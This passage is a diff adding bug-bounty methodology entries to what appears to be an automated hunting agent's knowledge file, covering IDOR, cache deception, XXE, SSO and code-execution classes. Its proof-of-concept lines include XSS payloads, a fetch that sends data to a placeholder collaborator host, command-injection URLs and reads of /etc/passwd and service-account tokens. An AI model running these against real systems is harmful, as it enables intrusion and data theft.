@@ -26246,3 +26246,326 @@ NOTE — §17 additions 2026-11-28B (§17.935–§17.941): seven slots from the 
 **Do not report:** the redirect difference alone — account creation plus the downstream session is the impact.
 
 NOTE — §17.942–§17.945 appended by the 2026-11-28 research intake (ledger §INTAKE-2026-11-28/22–/25, full text with SOURCE/STATUS/DEDUPE/HONESTY in `/root/bugbountyhuntingskills.md` and `/root/hackbot-architecture/knowledge/methodologies-2026-11-28.md`). Slots §17.935–§17.941 were written the same day by a concurrent pass; read those first for the OAuth `redirect_uri`, account-linking, composite-401, staged-upload, Revive email-change, finalize-identity and self-referential-check entries. No existing section was edited.
+
+### §17.946 — READ THE DERIVATIVE, NOT YOUR UPLOAD: A `tEXt` PROFILE CHUNK THAT NAMES A PATH MAKES THE RESIZER COPY THAT FILE INTO THE IMAGE IT HANDS BACK (CVE-2022-44268)
+
+**Also known as:** ImageMagick profile LFI; "arbitrary remote leak" via resize; metadata-driven file read.
+**Mechanism:** the converter expands the metadata of the source image while transforming it, so a profile entry whose value is a filesystem path is opened with the worker's privileges and the bytes are embedded in the output. The output is downloadable by the uploader, so the read is delivered through the app's own CDN.
+**Preconditions:** an upload + a way to fetch the TRANSFORMED artefact; no other privilege, no victim.
+**Detect:** server-side transform endpoints (`?_thumb`, `?w=`, `_preview`, avatar crop, image→PDF, archive preview); metadata that survives conversion; a pipeline shelling to ImageMagick/libvips/Ghostscript.
+**Proof of concept:** upload a PNG whose `tEXt` chunk is `profile=/etc/hostname`; download the resized copy; `identify -verbose out.png`; hex-decode the `Raw profile type:` block. Escalate the path, never the payload.
+**Fix shape:** strip all profiles on ingress (`-define profile:skip=*`), never trust a path from metadata, run the converter unprivileged with a per-tenant tmpdir.
+**Do not report:** a metadata echo with no file content (that is the separate, recorded `tEXt`→XSS class).
+
+### §17.947 — A PERMISSION THAT LETS YOU SUBMIT CODE THE SERVER RUNS IS AN ADMIN PERMISSION: THE SCRIPT EXECUTES AS THE SERVER, WHERE THE "CANNOT PROMOTE YOURSELF" CHECK DOES NOT EXIST
+
+**Also known as:** integration-script privesc; capability-vs-data permission; self-joinable role escalation.
+**Mechanism:** the authorization model treats "create integrations/webhooks/functions" as a feature permission, but the artefact is executed in the backend process, where it can call internal APIs the CALLER could never call. A role you can add yourself to therefore launders you into whatever that code can do.
+**Preconditions:** any seat (guest/member) and one self-service group/role join.
+**Detect:** roles you can add yourself to; any of them allowing a script/template/expression/scheduled job; a direct route guarded ("cannot change your own role") beside an indirect one that mutates the same field.
+**Proof of concept:** join the code-capable group, author a two-line script that calls the internal promotion API (Rocket.Chat: `this.Roles.addUserRoles("<self>","admin")` inside `process_incoming_request`), fire it, re-read your role.
+**Fix shape:** treat code-authoring as an admin capability; sandbox the script context away from the role store; re-authorize internal calls as the script's owner.
+**Do not report:** the ability to create a script with no escalation (self-DoS / own-tenant noise).
+
+### §17.948 — "VERIFIED EMAIL" MUST BE EARNED BY A MAILBOX ROUND-TRIP: IF ACCEPTING AN INVITE ADDRESSED TO AN ADDRESS YOU DO NOT OWN FLIPS THE FLAG, THAT FLAG IS A LOGIN TO EVERY SITE THAT MATCHES ACCOUNTS BY EMAIL
+
+**Also known as:** email-ownership proof bypass; IdP verification laundering; "match accounts using email addresses".
+**Mechanism:** the identity provider marks an address verified as a SIDE EFFECT of an unrelated flow (invite acceptance), and a relying party treats that flag as proof of mailbox control. The victim's address never receives a message and the victim never acts.
+**Preconditions:** a free IdP account; a relying party that matches accounts by email and has a user on the victim's corporate domain; the address unclaimed at the IdP.
+**Detect:** "Sign in with <IdP>" plus a "match by email"/"link by email" setting; an IdP invite that accepts an arbitrary address; the account page showing verified immediately after any non-mailbox action.
+**Proof of concept:** account A (confirmed) invites account B on the victim's corporate address; B accepts; read B's verification state; "Sign in with <IdP>" on the site that has that address as an admin.
+**Fix shape:** the verified flag may only be set by a mailbox round-trip; relying parties must not match on unverified or side-effect-verified addresses.
+**Do not report:** the flag difference alone — the relying-party session is the impact.
+
+### §17.949 — NORMALISE THE IDENTIFIER ON BOTH SIDES OF A UNIQUENESS CHECK: THE SAME TENANT UUID IN A DIFFERENT CASE CREATES A SECOND INTEGRATION AND ATTACHES YOU TO A STRANGER'S CONNECTED TENANT
+
+**Also known as:** duplicate-integration bypass; tenant-identifier case bypass; confused-deputy reconnect.
+**Mechanism:** the app enforces "one integration per downstream tenant" by comparing the identifier as a raw string, while the identity provider resolves it case-insensitively. The connect flow then performs consent with the platform's own service identity, so no victim action is needed.
+**Preconditions:** one account; one valid tenant/org identifier of a victim customer (enumerable, or visible in a public login page/mail header).
+**Detect:** connect flows where YOU type the tenant id/domain/account/cluster; a duplicate error that vanishes on re-casing (`ABCDEF`→`abcdef`), `%2D`, trailing dot, or domain-vs-id form.
+**Proof of concept:** connect the same tenant twice in two cases; read back which tenant the new integration is bound to; fetch through it.
+**Fix shape:** canonicalise (lowercase, decode, strip trailing dot) before the uniqueness query and store the canonical form.
+**Do not report:** the case difference with no second binding.
+
+### §17.950 — DECODE EVERY OPAQUE GRAPHQL ID: A RELAY ID IS BASE64 OF A DATABASE KEY, AND A COMPOSITE `<a>-<b>` ONE TURNS AN IDOR INTO A TWO-INTEGER ENUMERATION YOU CAN RUN LOGGED OUT
+
+**Also known as:** relay-id decoding; composite global id; unauthenticated `node(id:)`.
+**Mechanism:** `node(id:)`/`*ById` resolves by key before any visibility check, and this key is a plaintext type plus small adjacent integers. Two enumerations replace one IDOR, and no session is required.
+**Preconditions:** none — no account, no token. (If the resolver does require a session, it is still BOLA on a computable key.)
+**Detect:** `base64("Type:id")`, `gid://…/Type/<a>-<b>`, `urn:…`; a null node for garbage ids (resolver runs pre-authz); newly added `*Document`/`*Index`/`*Group` types.
+**Proof of concept:** decode an id you were legitimately given, re-encode `Type/<n+1>`, send with the `Authorization`/cookie header DELETED, diff against a garbage id.
+**Fix shape:** authorize inside the type resolver; never encrypt-free composite keys; per-object visibility checks after resolution.
+**Do not report:** schema introspection or an id you cannot populate.
+
+### §17.951 — DEVICE-TRUST OUTLIVES THE IDENTITY IT WAS GRANTED FOR: CHANGE THE ACCOUNT EMAIL AFTER ENROLLING AND EVERY FUTURE LOGIN SKIPS THE SECOND FACTOR
+
+**Also known as:** remember-this-device laundering; 2FA exemption keyed to the browser; identity re-keying.
+**Mechanism:** the "trust this device for N days" record is evaluated against the browser, and the email/identity change neither re-verifies nor invalidates it, so a session and all later logins keep skipping OTP for an address whose owner never registered.
+**Preconditions:** one self-registered account; no victim credential, no victim action.
+**Detect:** a device-trust cookie/row plus an identity change accepted without password or verification; sessions surviving the change; signup refusing an address "already in use" whose owner never signed up.
+**Proof of concept:** enrol 2FA, tick trust-device, change email to an unverified second address, log out/in — note whether OTP is demanded; repeat to an address you do not own and watch the signup collision.
+**Fix shape:** invalidate device-trust and sessions on any identity-key change; require proof of the new address before it becomes the login key.
+**Do not report:** the trust window length or "2FA can be skipped on your own device".
+
+### §17.952 — AN IMPORTER TAKES ITS DATA MODEL FROM THE UPSTREAM YOU NAME: TEST EVERY IMPORTED FIELD SEPARATELY, BECAUSE THE ONE RENDERED AS A COLOUR/URL/CLASS IS THE ONE THAT SKIPS THE ESCAPING
+
+**Also known as:** caller-chosen import upstream; third-party import stored XSS.
+**Mechanism:** import/sync features accept a base URL (`github_hostname`, `source_url`, `registry`, `instance`), so the attacker authors every field the app then stores and renders; escaping is applied per field, and colour/URL/class attributes are the habitual omissions.
+**Preconditions:** an account that can create/import; a victim (any role, incl. admin) who opens the rendered list.
+**Detect:** import endpoints with an endpoint/host parameter or a "self-hosted <X>" option; imported objects later rendered (labels, tags, categories, statuses, swatches); a provider that constrains the field normally (so the override is the only way in).
+**Proof of concept:** host a 20-line JSON server returning `"><img src=x onerror=alert(1)>` in each field in turn; `POST /api/v4/import/github` with `github_hostname=http://YOUR_IP:PORT`; open the imported labels page.
+**Fix shape:** validate every imported field by type (colour = `#hex`), escape at render, never accept a caller-chosen upstream in a privileged importer.
+**Do not report:** an import that renders escaped values, or a link-scheme payload that needs a click-through to a foreign origin.
+
+NOTE — §17.946–§17.952 appended by the 2026-11-29 research intake (ledger §INTAKE-2026-11-29/01–/08; full text with SOURCE/ROUTE/STATUS/DEDUPE/HONESTY in `/root/bugbountyhuntingskills.md` and `/root/hackbot-architecture/knowledge/methodologies-2026-11-29.md`). Sources: HackerOne #1858574 (ImageMagick profile LFI, CVE-2022-44268), #501081 (Rocket.Chat guest→admin via integration script), #2037902 (Jetpack SSO email-match), #2094346 (Cloudflare CASB tenant-UUID casing), #1618347 (HackerOne Relay-id unauth disclosure), #2885636 (drugs.com device-trust laundering), #1665658 (GitLab label-colour stored XSS). No existing section was edited; FRESHNESS on every entry is stated in the ledger.
+
+
+## §17 additions — knowledge-intake 2026-11-29B (7 new general methods: §17.953–§17.959)
+
+### §17.953 — AN OWNERSHIP-TRANSFER VERB IS THE STRONGEST READ PRIMITIVE: `cloneAttachment(sourceId, parentId=mine)` THEN READ IT THROUGH THE PLAIN DOWNLOAD SERVLET
+
+**Also known as:** clone/copy-to-me IDOR; re-parenting as a read; transfer-then-read.
+**Mechanism:** the platform's ACL is evaluated against the object's CURRENT parent/owner. A clone/copy/attach/move action that validates only the DESTINATION lets you point a foreign object at a record you own, after which every ordinary read path (download servlet, list view, GET by id) authorizes on your own ownership and serves the bytes.
+**Preconditions:** one low-privilege account; an action that takes `{objectId, parentId|recordId|ownerId}`; object ids that are enumerable or predictable (Salesforce 15/18-char ids and their `00P`/`069` prefixes are).
+**Detect:** custom controller methods invoked through a client-supplied dispatch descriptor (`aura://`, `serviceComponent://`, `apex://<NS>.<Controller>/ACTION$<method>`); any body carrying TWO ids where one is a destination you own; a download route that takes the id alone.
+**Proof of concept:** enumerate (`getItems` with `entityNameOrId:Attachment, pageSize:2000`), then `{"descriptor":"apex://ExAM.FileUploadController/ACTION$cloneAttachment","params":{"attachmentId":"<foreign>","parentId":"<mine>"}}`, then `GET /servlet/servlet.FileDownload?file=<newId>` in the same session.
+**Fix shape:** authorize the SOURCE object and the operation, not the destination; make clone/copy server-side re-derive the source's read permission for the caller.
+**Do not report:** a clone that returns a copy of an object you could already read.
+
+### §17.954 — A WRITE ACTION AUTHORIZED BY THE **READ** PREDICATE: `can?(:view, target)` GATES A STATE CHANGE, SO VISIBILITY BECOMES WRITE AUTHORITY
+
+**Also known as:** predicate reuse; wrong-verb ACL; read-implies-write.
+**Mechanism:** a state-changing endpoint takes a second object id as the thing to act ON or point AT, and the guard asks a visibility question about it. Any object the actor can merely see (shared, limited-disclosed, cross-organization) then accepts a mutation.
+**Preconditions:** a low role that can perform the action at all; ids of objects the actor can read but whose owner/tenant differs.
+**Detect:** body parameters that name a foreign object — `original_report_id`, `duplicate_of`, `parent_id`, `merge_into`, `reply_to`, `attach_to`, `link_id`, `reopen_as`, `copy_of`; guards spelled `can?(:view, …)`, `can_read`, `is_visible_to`, `has_access`, `shared_with`; a `404` for ids you cannot see next to a `200` for ids you can (that difference is the read predicate executing).
+**Proof of concept:** replay a bulk action with the anchor id set to an object from another tenant you can read; `200` plus a mutated panel on the victim object is the proof.
+**Fix shape:** authorize the specific verb on the specific object; never let a `:view`-class predicate satisfy a write.
+**Do not report:** an action that re-checks ownership and 403s.
+
+### §17.955 — THE TRANSFER IS THE QUERY, THE RECEIPT IS THE RESPONSE: NAME AN ARBITRARY RECIPIENT ID IN A PAYOUT/INVITE/GRANT YOU ARE ALLOWED TO MAKE, THEN READ YOUR OWN LEDGER
+
+**Also known as:** recipient-consent bypass → PII oracle; counterparty disclosure.
+**Mechanism:** "pay/credit/award/invite this user" accepts a caller-chosen recipient id with no recipient consent, and the resulting row is rendered to the SENDER with the recipient's account object resolved (email, username, pending invitation email+token). A legitimate write becomes an unentitled read.
+**Preconditions:** an account that can perform the transfer and read its own history; a second account you own for the control.
+**Detect:** `recipient_id`, `payee`, `beneficiary`, `invitee`, `assignee` in a create call; ledger views (`bounties`, `payouts`, `transactions`, `credits`, `audit log`, `activity feed`, CSV export, receipt email) whose row type includes account attributes rather than just amounts; an audit line interpolating the counterparty's profile instead of an opaque id.
+**Proof of concept:** award the minimum to your second account, then query the history for the fields; then repeat once against a stranger's id and stop at proof.
+**Fix shape:** render counterparty ids/usernames only; never resolve the recipient's private profile into the sender's views; require recipient acceptance before linking identities.
+**Do not report:** a ledger that shows only masked handles or amounts.
+
+### §17.956 — A PENDING INVITATION WIDENS OBJECT VISIBILITY TO **ANONYMOUS** CALLERS: ADD A COLLABORATOR BY EMAIL AND THE PRIVATE OBJECT ANSWERS `object(id:)` WITH NO SESSION
+
+**Also known as:** invite-state-induced visibility; unauthenticated shadow share.
+**Mechanism:** the "can this be seen" predicate ORs `has_pending_invitation` with the ownership test, and it is evaluated against the REQUEST rather than against the invitee's identity — so a half-completed share makes the object world-readable.
+**Preconditions:** the ability to add a collaborator/guest by arbitrary email on any object; the invitee never has to accept or exist.
+**Detect:** `object(id:)` / `byId` resolvers answering without a cookie; visibility predicates naming collaborators/invitations/shares/members/guests; the inversion test — anonymous `200` for an id that `403`s when sent with an unrelated user's cookie.
+**Proof of concept:** invite `anyone@example.com` to a private object, then request it from a clean browser with no cookies and compare against an unrelated logged-in user.
+**Fix shape:** bind the invitation to the invited identity and evaluate visibility for that identity only; never let a pending state set a global visible flag.
+**Do not report:** an invite that only works for the invited mailbox.
+
+### §17.957 — THE OTP PROVES THE MAILBOX, NOT THE TENANT: SWAP THE `team_id` IN THE SIGNUP/ACCEPT BODY AND SELF-ENROL INTO ANY WORKSPACE
+
+**Also known as:** tenant-choice decoupling; OTP not bound to context.
+**Mechanism:** the accept-invitation/signup call carries the identity proof (OTP/code/magic link) and the tenant identifier as independent fields; the code is validated as "this string is live" instead of "this code was issued for this mailbox AND this tenant", so the tenant is free.
+**Preconditions:** one controllable mailbox; any live invitation (your own workspace or a colleague's); a target tenant whose id is discoverable (invite link, public handle, directory).
+**Detect:** any request carrying both a proof and a tenant/org/role field (`team_id`, `workspace_id`, `org_id`, `site`, `role`); the OTP email itself containing the tenant id (a sign a cross-check was intended); an API/mobile twin of the web accept flow.
+**Proof of concept:** capture a full accept call, change ONLY the tenant id, re-send with the SAME code, then list your workspaces to prove where the membership landed.
+**Fix shape:** issue the code bound to (mailbox, tenant, role) server-side and reject any mismatch; treat the body's tenant as a hint, never a selector.
+**Do not report:** a flow that rejects a mismatched tenant.
+
+### §17.958 — DIFF THE `Cache-Control` ON `<dynamic-path><ext>` BEFORE HUNTING DELIMITERS: AN ASSET MIDDLEWARE THAT RE-STAMPS `max-age` TURNS EVERY `.svg` INTO A CACHE KEY
+
+**Also known as:** extension-triggered header rewrite; static-middleware cache deception.
+**Mechanism:** the dynamic route resolves for a path with a static extension, but the static/asset middleware overwrites the response's cache directive (e.g. `private, max-age=0, no-cache, no-store` -> `private, max-age=31536000`). The CDN then has both ingredients it needs and the per-user body is stored publicly.
+**Preconditions:** an authenticated JSON/HTML endpoint returning per-user data; a CDN in front; a victim who opens one URL while signed in.
+**Detect:** the header, not the body, is the oracle — request the clean path and each `.<ext>` variant (`.svg`, `.css`, `.js`, `.png`, `.ico`, `.avif`, `.map`) with your session and diff `Cache-Control`/`Vary`; look for `server-timing: cdn-cache; desc=MISS` or `cf-cache-status: DYNAMIC` on the clean path (the cache is a candidate, the rule just has not matched); a JSON content-type surviving the extension.
+**Proof of concept:** authenticated `GET <path>.svg` -> capture the rewritten header -> repeat cookie-less and compare bytes with your authenticated copy.
+**Fix shape:** decide cacheability before routing; never let an asset handler set headers on a dynamic response; reject unknown extensions on API routes.
+**Do not report:** `private, no-store` intact on the extension variant.
+
+### §17.959 — DELIMITER FUZZING MUST INCLUDE REPETITION: `;` KEEPS THE REQUEST `DYNAMIC`, `;;` SPLITS THE CDN PARSER AND LETS THE TRAILING EXTENSION WIN
+
+**Also known as:** doubled-delimiter cache deception; matrix-parameter confusion.
+**Mechanism:** the CDN sanitises ONE `;` as a legitimate path parameter and keeps the request dynamic; a doubled delimiter creates an empty segment plus a new path boundary, so the classifier strips the extra characters and honours the static suffix while the origin still resolves the dynamic handler.
+**Preconditions:** a per-user page behind a CDN that reports `DYNAMIC`; an origin that ignores path-info after `;` (Java matrix params, PHP path-info, IIS).
+**Detect:** `DYNAMIC` at delimiter count 1 and `MISS`/`HIT` at count 2 or 3, on the same path; a 404 from the extension alone.
+**Proof of concept:** `<path>;x.css` -> still `DYNAMIC`; `<path>;;x.css` -> `MISS`; open the doubled form in a clean browser and read the victim's cached page.
+**Fix shape:** normalise repeated delimiters identically at edge and origin; never cache a response whose `Vary`/`Cache-Control` came from a route that did not serve it.
+**Do not report:** a delimiter that changes the body but never the cache status.
+
+NOTE — §17.953–§17.959 appended by the 2026-11-29 second research intake (ledger §INTAKE-2026-11-29/09–/16; full SOURCE/ROUTE/STATUS/DEDUPE/HONESTY text in `/root/bugbountyhuntingskills.md` and `/root/hackbot-architecture/knowledge/methodologies-2026-11-29.md`). Sources: HackerOne #2950536 (Salesforce clone-attachment IDOR), #2516250 + #2513082 (`can?(:view)` gating a bulk write), #2382120 + #2404415 (bounty `recipient_id` -> email disclosure), #2312029 (pending invitation -> anonymous report title read), #1716016 (Slack `signup.createUser` `team_id` swap); Medium 2026 (extension-triggered `Cache-Control` rewrite) and Mahmoud Khalid 2026-02-04 (`;;cache.css` delimiter count). No existing section was edited.
+
+### §17.960 — THE IDENTITY IS A REQUEST HEADER THE CLIENT SETS: `Cert-UID: <any admin>` PLUS A "REGISTER A LOCATION, THEN DOWNLOAD IT" API IS AN ANONYMOUS ARBITRARY FILE READ
+
+**Also known as:** asserted-identity header bypass; peer-authentication header spoof; two-step store-then-serve file read.
+**Mechanism:** the service takes the caller's identity from a plain, unsigned header (`Cert-UID`, `X-User`, `Remote-User`, `X-WEBAUTH-USER`) that is only safe when an authenticating proxy sets and strips it; reachable directly, any client becomes any user. Attach it to a file API split into "create a record naming a `location`" and "download by record id" and the location is free text (`file:/etc/passwd`), so the read becomes an arbitrary file read.
+**Preconditions:** network reach to the service (no account); the service trusts a header for identity/role; a create-record endpoint whose `location`/`path`/`href` field is caller-controlled and re-served by a download route.
+**Detect:** the identity header appears in docs, a proxy config, or an error message; a scheme-prefixed location (`file:`, `apache:`, `nginx:`, `s3:`) branching into different delivery mechanisms; a role gate that a spoofed header satisfies; a file "register" call followed by a "fetch" call.
+**Proof of concept:** set the header to an admin name, create a record with `location: file:/<target>`, then `GET` the record through the download route; escalate to the DB config and the in-cluster service-account token.
+**Fix shape:** authenticate at the service or bind the header to a verified peer; refuse to honour a stored path without re-resolving it against an allowlist at read time; bind the record to the uploading identity.
+**Do not report:** a header that is stripped and re-set by a proxy you cannot bypass.
+
+### §17.961 — A "DESTINATION" FIELD IS A WRITE SINK: PROVE `os.makedirs`-SHAPED TRAVERSAL WITH A DIRECTORY, NOT A FILE
+
+**Also known as:** log-destination traversal; directory-creation primitive.
+**Mechanism:** capture/export/backup/transcode endpoints take a destination (`path`, `log_dir`, `output`, `dest`, `save_to`) and join it onto a base path, then `mkdir -p`/`Files.createDirectories`/`makedirs` it with no comparison to the configured root. Directory creation needs no content, no overwrite and no read — the side effect IS the proof, and the same logger usually writes its capture there next.
+**Preconditions:** reach to the "start capture / start export / save report" route (often a second, unauthenticated port); a destination parameter.
+**Detect:** a "start/begin/record/watch" verb on a capture feature; a destination parameter echoed back ("writing to …", "created"); an `isdir`/`makedirs`/`mkdir -p` downstream of request data; the port has no auth while the rest of the product does.
+**Proof of concept:** `POST /<x>/start` with `path=../../tmp/pwned_ait`, then confirm the directory exists via a second request, a path echo, or a listing endpoint.
+**Fix shape:** resolve the path and require containment under the configured root (`abspath` + separator-terminated prefix); never accept a destination from the request when the product can derive it.
+**Do not report:** a traversal that only changes an error message.
+
+### §17.962 — NEVER ACCEPT "DOCTYPE IS FILTERED": A SINGLE-LINE REGEX LOSES TO A NEWLINE, AND ONLY THE PARSER'S ENTITY FLAGS CLOSE XXE
+
+**Also known as:** filter-grammar mismatch; non-DOTALL DOCTYPE bypass.
+**Mechanism:** the sanitizer is a behavioural blacklist written as a one-line regex (`<!DOCTYPE.*?>`), which cannot match a declaration containing a newline; the parser behind it still has external general/parameter entities enabled, so the multi-line prologue reaches entity expansion. The fix is `parse-str`/`DocumentBuilderFactory` options, not a better regex — and the presence of a regex is itself the tell.
+**Preconditions:** server-side XML parsing (search/ingest/authorship/export APIs); any sanitizer written as a string substitution.
+**Detect:** a DOCTYPE rejection phrased as a substitution ("DOCTYPE not allowed", bare 400 with no parser message); `<!DOCTYPE` near `replace`/`replaceAll`/`str_replace` in a repo or config; a parser invocation with no explicit entity configuration; response time scaling with entity-reference count.
+**Proof of concept:** send the same DOCTYPE twice — one line, then with `\n` after `<!DOCTYPE` — with your collaborator as the SYSTEM id, and diff blocked vs parsed vs timeout; then chain parameter entities for OOB file read (AWS account id, ECS ARN, hostnames).
+**Fix shape:** disable external general/parameter entities and external DTD loading at the parser; treat a DOCTYPE as a parse error, not something to strip.
+**Do not report:** a parser that resolves nothing outbound (measured, with a collaborator).
+
+### §17.963 — "DESERIALIZATION" INCLUDES EVERY LANGUAGE'S READ STEP: CLOJURE `read-string` IS `eval`, SO A SEARCH-VALIDATION PARAMETER IS RCE
+
+**Also known as:** reader-macro injection; EDN vs read-string.
+**Mechanism:** `clojure.core/read-string` runs the reader, which evaluates (`#=(...)`), constructs (`#inst`, `#uuid`) and dispatches tagged literals through `*data-readers*`; a "validate this structured query" step is therefore execution. `clojure.edn/read-string` is the safe twin.
+**Preconditions:** a Clojure/Java backend; a parameter documented as a query/filter/sort clause; unauthenticated or low-privilege reach.
+**Detect:** ring/compojure/reitit error pages, `clojure.lang.RT` frames, EDN-shaped defaults in responses; API docs describing a clause parameter; a source grep for `(read-string ` with request data, or `*read-eval*` true.
+**Proof of concept:** three rungs in the query parameter — `#inst "2026-01-01"` (round-trips = a reader, not a JSON parser), `#uuid "000…"`, then a reader-eval form whose only effect is a DNS hit you can see.
+**Fix shape:** parse with `clojure.edn/read-string`, never `read-string`/`eval` on request data; keep `*read-eval*` false.
+**Do not report:** a Clojure service that rejects `#inst` at the parser (measured).
+
+### §17.964 — THE PRESIGN ENDPOINT IS A SIGNING ORACLE: FIND THE LEGACY FIELD THAT TAKES THE WHOLE OBJECT KEY, NOT JUST A SUFFIX
+
+**Also known as:** server-minted signature abuse; key-suffix vs s3_path.
+**Mechanism:** a "mint a signed URL / upload policy" call takes the object key from the client and signs it, so the signature proves the SERVER's consent, not the CALLER's authorization. Newer code often narrows the field to a suffix or filename while an older/internal field still accepts the full path — diffing the JS bundle against the captured call finds it.
+**Preconditions:** any account on an app that fronts object storage; the target key obtainable (exports, signed download URLs, shared links, OSINT).
+**Detect:** two competing parameters for the same job (`key`, `path`, `s3_path`, `object` vs `*_suffix`, `filename`, `prefix`); a presign response whose credential scope is broader than the requested object; a signature that still validates after only the key changes.
+**Proof of concept:** re-send your own presign request with only the key changed, then with a key lifted from another tenant's signed download URL; judge the SIGNATURE SCOPE, not the status.
+**Fix shape:** derive the key server-side from an authorized record; never let the client name the object on a signing call; scope policies to exact keys.
+**Do not report:** a signer that returns `AccessDenied` for a key you do not own (record the negative).
+
+### §17.965 — "THIS ENDPOINT IS FOR SUBMITTING" DESCRIBES THE UI, NOT THE ROUTER: `GET` A WRITE-ONLY PATH AND IT MAY RETURN EVERY TENANT'S COLLECTION
+
+**Also known as:** BFLA across the method axis; generated-route read action.
+**Mechanism:** frameworks register a read action beside the write action on the same path (Rails `resources`, DRF `ViewSet`, Laravel `apiResource`, FastAPI router defaults), and the permission decorator sits on one handler only. A submission/ticket/complaint endpoint then answers `GET` — or `HEAD`/`OPTIONS`/`PUT`/`PATCH` — with a global, unfiltered collection.
+**Preconditions:** any authenticated low-privilege account; a resource the product only writes.
+**Detect:** a form-submission feature (submit/report/ticket/application/escalation); `Allow:` or `Access-Control-Allow-Methods` naming verbs the UI never uses; a 200 where a 405 was expected; rows you never created.
+**Proof of concept:** replay the write-only URL with each verb as the weakest account you hold and compare against your own submission; a foreign-org row is the finding, an empty collection or 405 is a measured negative worth recording.
+**Fix shape:** authorize the resource, not the handler; deny unregistered verbs at the router.
+**Do not report:** a wrong-verb 500 (that is the recorded verb artefact, not an outage and not a finding).
+
+
+NOTE — §17.960–§17.965 appended by the 2026-11-29 THIRD research intake (ledger §INTAKE-2026-11-29/17–/23; full SOURCE/ROUTE/STATUS/DEDUPE/HONESTY text in `/root/bugbountyhuntingskills.md` and `/root/hackbot-architecture/knowledge/methodologies-2026-11-29.md`). Sources: NASA SDTP `Cert-UID` arbitrary file read (Bugcrowd disclosure, 2026-06-08) · NASA AIT-Core BSC `path`→`makedirs` (2026-06-08) · NASA CMR AQL multi-line-DOCTYPE XXE via non-DOTALL regex (2026-03-17, CVSS 9.1, corroborated from `xml.clj` + PR #2378) · NASA CMR `clojure.core/read-string` RCE (2026-03-20) · Asana S3 `s3_path` signing oracle vs the safe `key_suffix` (2025-11-10) · FCC DIRS `GET` on a submit-only endpoint returns all tenants' PII (2026-05-08). All six STATUS: UNVERIFIED by us.
+
+
+## §17 additions — knowledge-intake 2026-11-29C (5 new general methods: §17.970–§17.974)
+
+### §17.970 — THE CLIENT OPENS A URL THE SERVER CHOSE: UNVALIDATED `authorization_endpoint` → `window.open` = ORIGIN XSS, AND THE LOCAL PROXY TOKEN IN THE POPUP URL = COMMAND EXECUTION
+
+**Also known as:** untrusted auth-URL launch; scheme check without quoting; MCP client RCE.
+**Mechanism:** an OAuth/connect flow asks the remote server where to authenticate and the client hands that string to a launcher — `window.open(url)` (XSS on the client's origin, `window.opener` intact) or `cmd.exe /c start <url>` / PowerShell `Start-Process "<url>"` (command line, because `&` and `$(…)` survive). A scheme allowlist proves the prefix and nothing else.
+**Preconditions:** the victim connects to one attacker-controlled server/connector (MCP server, integration, feed, device-link); a local helper/proxy that spawns `stdio` commands and authenticates with a token the web UI can read (`?MCP_PROXY_AUTH_TOKEN=…`).
+**Detect:** server-supplied URLs reaching `window.open`, `openExternal`, `xdg-open`, `open`, `cmd /c start`, `Start-Process`, `rundll32 url,OpenURL`; a `startsWith("http")` check followed by string concatenation into a shell; a `127.0.0.1` proxy route taking `command=`/`exec`/`spawn` with a bearer token in a query parameter or in `location.search`; CSP absent on the page that opens the popup (the same bug is inert behind a strong CSP — ChatGPT's was).
+**Proof of concept:** return `javascript:fetch('//COLLAB/'+document.domain)//` as the authorization URL; for a CLI return `http://HOST/&id&rem `. Then read `MCP_PROXY_AUTH_TOKEN`-style secrets and POST `/stdio?command=<base64>`.
+**Fix shape:** allowlist the scheme AND the host; pass the URL as an argument array, never through a shell; keep proxy tokens out of URLs; CSP on the launching page.
+**Do not report:** a client that refuses non-https auth URLs, or a popup whose CSP blocks the scheme.
+
+### §17.971 — AN UPDATER IS A PRE-AUTH DEPLOYMENT TOOL INSIDE THE DOC ROOT: PLANT THE FILE ITS SKIP LIST FORGETS, AND IT IS COPIED OVER THE LIVE CONFIG
+
+**Also known as:** extracted-installer race; TOCTOU in an upgrade tree; skip-list gap.
+**Mechanism:** during an update the app extracts a full, independently bootstrappable copy of itself into a web-served directory (`wp-content/upgrade`, `tmp/`, `storage/`, `.old/`). The bundled installer self-checks for a config only inside its own subtree, so it behaves as a fresh site and writes one without auth. The copier then copies the distribution root over the live one, and its exclude list (`wp-content`, `version.php`) does not name the file you added.
+**Preconditions:** a package containing the setup script is being installed (a full/no-content/new-bundled/localized/beta package — the site's own update-check API tells you which); the upgrade dir is web-readable and executes code; the package name (hence directory) is predictable or disclosed; a few hundred ms of window.
+**Detect:** an installation/setup/config-writer reachable under a deploy path; `file_exists('../wp-config.php')`-style self-scoped checks; an exclude/skip array shorter than the file set being copied; `Content-Disposition`/`X-Archive-Name` naming the extraction directory; `wp-content/upgrade/*/wordpress/wp-admin/setup-config.php` returning 200 during an update and 404 before/after.
+**Proof of concept:** during an update, `POST` DB fields to the temp setup script so it writes a config pointing at a database you control; then let the update finish and complete the first-install flow against that empty DB.
+**Fix shape:** extract outside the doc root; refuse to copy files not present in the signed package manifest; make the installer require proof that it is a new deployment.
+**Do not report:** an upgrade directory that does not execute code, or a package whose manifest rejects added files.
+
+### §17.972 — DUPLICATE-PREVENTION IMPLEMENTED AS "NOT THE LAST ONE" IS DEFEATED BY ALTERNATION: A B A B STACKS FOREVER
+
+**Also known as:** pairwise uniqueness check; coupon alternation; running-total vs original-subtotal.
+**Mechanism:** the apply-coupon/promo/credit endpoint compares the submitted code with the PREVIOUSLY applied one instead of the set of all applied ones, and the discount is computed additively on the original subtotal with no cumulative cap. Two valid codes alternated each pass every check.
+**Preconditions:** an account that can reach checkout; two valid public codes; no cap on total discount; a checkout that trusts the stored total instead of recomputing.
+**Detect:** per-order limits phrased "no duplicate coupon"; two codes of 30% and 20% producing 50% then 100%; `GET /cart` showing `discount == subtotal` and `can_checkout: true`; discounts computed from `subtotal` rather than `running_total`.
+**Proof of concept:** `A, B, A, B` on the apply endpoint, then read the cart: total discount equals the sum of every coupon; checkout at 0.00.
+**Fix shape:** validate against the SET of applied promotions; enforce per-code and cumulative caps server-side; recompute the payable amount at capture.
+**Do not report:** a second application of the same code rejected non-consecutively, or a discount capped below 100%.
+
+### §17.973 — `SameSite=Lax` IS NOT A WEB-CACHE-DECEPTION MITIGATION: DELIVERY IS A TOP-LEVEL NAVIGATION, SO CACHE THE VICTIM'S OWN HOMEPAGE WITH A `<meta refresh>` AND A KEY YOU CHOSE
+
+**Also known as:** Lax-compatible WCD; meta-refresh delivery; per-victim cache key.
